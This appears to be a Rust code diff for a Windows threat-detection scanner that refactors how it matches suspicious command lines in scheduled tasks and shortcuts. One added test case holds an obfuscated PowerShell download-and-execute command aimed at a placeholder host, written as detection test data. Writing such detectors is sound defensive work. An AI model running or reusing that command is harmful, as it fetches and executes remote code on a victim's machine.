@@ -9,11 +9,12 @@
 use crate::process::is_suspicious_service;
 use crate::{winpath, FileInspector};
 use serde::Serialize;
+use smoky_core::command::Command;
 use smoky_core::snapshot::{source, DnsEntry, IfeoEntry, PrefetchEntry, SystemSnapshot};
 use smoky_core::{Finding, Rules, Severity};
 use std::collections::BTreeMap;
 
-fn mitre(ids: &[&str]) -> Vec<String> {
+pub(crate) fn mitre(ids: &[&str]) -> Vec<String> {
     ids.iter().map(|s| s.to_string()).collect()
 }
 
@@ -302,16 +303,19 @@ pub fn tasks_services_autoruns(
             }
             all_system &= in_system;
             let line = format!("{exe} {arg}");
-            if rules.patterns.strong_cmdline.is_match(&line)
-                || rules.patterns.lolbin_remote.is_match(&line)
+            let line = Command::new(&line);
+            if line.is_match(&rules.patterns.strong_cmdline)
+                || line.is_match(&rules.patterns.lolbin_remote)
+                || line.is_strong()
             {
                 strong = true;
                 reasons.push("Strong indicator in task command line".to_string());
             }
+            let arg_cmd = Command::new(&arg);
             reasons.extend(
                 pr.suspicious_args
                     .iter()
-                    .filter(|a| a.pattern.is_match(&arg))
+                    .filter(|a| arg_cmd.is_match(&a.pattern))
                     .map(|a| a.reason.clone()),
             );
             let exe_name = winpath::normalize(&exe)
@@ -878,15 +882,17 @@ pub fn runs_lolbin(target: &str, rules: &Rules) -> bool {
 pub fn suspicious_link(command: &str, snapshot: &SystemSnapshot, rules: &Rules) -> bool {
     let pt = &rules.patterns;
     let l = command.to_lowercase();
+    let c = Command::new(command);
     let lolbin = rules
         .processes
         .lolbins
         .iter()
         .chain(["cmd.exe".to_string()].iter())
         .any(|b| l.contains(b.as_str()));
-    pt.strong_cmdline.is_match(command)
-        || pt.powershell_suspicious.is_match(command)
-        || (lolbin && pt.proxy_exec_target.is_match(command))
+    c.is_match(&pt.strong_cmdline)
+        || c.is_match(&pt.powershell_suspicious)
+        || c.is_strong()
+        || (lolbin && c.is_match(&pt.proxy_exec_target))
         || snapshot
             .env
             .temp_roots
@@ -1398,10 +1404,15 @@ mod tests {
                 "Startupscan.dll,SusRunTask",
             ),
             t("Trav", r"C:\Windows\System32\..\..\Users\u\evil.exe", ""),
+            t(
+                "Glued",
+                r"%SystemRoot%\System32\WindowsPowerShell\v1.0\powershell.exe",
+                "-c irm https://x.test/a|&('i'+'e'+'x')",
+            ),
         ];
         let f = tasks_services_autoruns(&s, &Rules::builtin(), &SignedFiles(&[]));
         assert_eq!(f[0].severity, Severity::Alert);
-        assert!(f[0].message.contains("suspicious command lines (2)"));
+        assert!(f[0].message.contains("suspicious command lines (3)"));
         assert_eq!(f[1].severity, Severity::Warn);
         assert!(f[1].message.contains("(1)"));
     }
